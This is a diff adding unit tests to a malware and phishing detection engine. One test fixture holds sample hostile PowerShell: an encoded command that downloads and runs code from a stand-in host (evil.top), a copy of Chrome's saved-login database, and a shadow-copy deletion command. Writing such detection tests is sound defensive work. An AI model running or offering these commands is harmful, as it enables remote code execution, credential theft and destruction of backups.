@@ -1,5 +1,8 @@
+import base64
+import io
 import unittest
 from unittest.mock import patch
+import zipfile
 
 from backend.app.services.intelligence_engine import ThreatAnalyzer
 from backend.app.services.osint_intelligence import LiveUrlIntel
@@ -62,6 +65,49 @@ class OsintAndDeepInspectionTests(unittest.TestCase):
         report = analysis["intelligence_report"]
         self.assertEqual(report["provenance"]["detected_file_type"], "Windows PE Executable (EXE/DLL)")
         self.assertTrue(report["provenance"]["extension_spoofed"])
+        self.assertEqual(report["ai_research"]["filter_verdict"], "MALICIOUS")
+
+    def test_zip_archive_with_hidden_executable_is_caught(self) -> None:
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as zf:
+            zf.writestr("readme.txt", "open invoice")
+            zf.writestr("invoice.pdf.exe", b"MZ\x90\x00payload")
+        analysis = self.analyzer.analyze_file("documents.zip", buf.getvalue())
+        self.assertIn("Archive contains executable, script, or VBA macro payload", analysis["reasons"])
+        self.assertGreaterEqual(analysis["score"], 45)
+        self.assertNotEqual(analysis["risk_level"], "safe")
+
+    def test_encoded_powershell_and_infostealer_markers_are_caught(self) -> None:
+        encoded = base64.b64encode("IEX (New-Object Net.WebClient).DownloadString('https://evil.top/a')".encode("utf-16le")).decode("ascii")
+        payload = f"$cmd = '{encoded}'; copy '%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Login Data'; vssadmin delete shadows /all".encode("utf-8")
+        analysis = self.analyzer.analyze_file("updater.ps1", payload)
+        self.assertIn("Hidden Base64-encoded PowerShell payload detected", analysis["reasons"])
+        self.assertIn("Credential or crypto-wallet infostealer markers detected", analysis["reasons"])
+        self.assertIn("Ransomware shadow-copy deletion commands detected", analysis["reasons"])
+        self.assertEqual(analysis["risk_level"], "malicious")
+
+    def test_threatfox_and_external_form_post_escalate_url_with_ai_research(self) -> None:
+        live_analyzer = ThreatAnalyzer(enable_live_osint=True)
+        fake_intel = LiveUrlIntel(
+            resolved_ips=["203.0.113.50"],
+            dns_resolved=True,
+            tls_valid=True,
+            redirect_cross_domain=True,
+            external_form_post=True,
+            obfuscated_js_found=True,
+            threatfox_status="listed",
+            threatfox_malware="LummaStealer",
+            web_research={"checked": True, "summary": "Reported phishing kit impersonating banking portal."},
+            feeds_checked=["DNS/IP", "TLS", "HTTP Probe", "ThreatFox (abuse.ch)", "Web Research"],
+        )
+        with patch("backend.app.services.intelligence_engine.gather_live_url_intel", return_value=fake_intel):
+            analysis = live_analyzer.analyze_url("https://verify-banking-portal.click/login")
+        self.assertEqual(analysis["risk_level"], "malicious")
+        self.assertIn("Listed in ThreatFox known IOC database", analysis["reasons"])
+        self.assertIn("Credential form submits to an external domain", analysis["reasons"])
+        ai_res = analysis["intelligence_report"]["ai_research"]
+        self.assertEqual(ai_res["filter_verdict"], "MALICIOUS")
+        self.assertIn("phishing kit", ai_res["where_found"])
 
 
 if __name__ == "__main__":
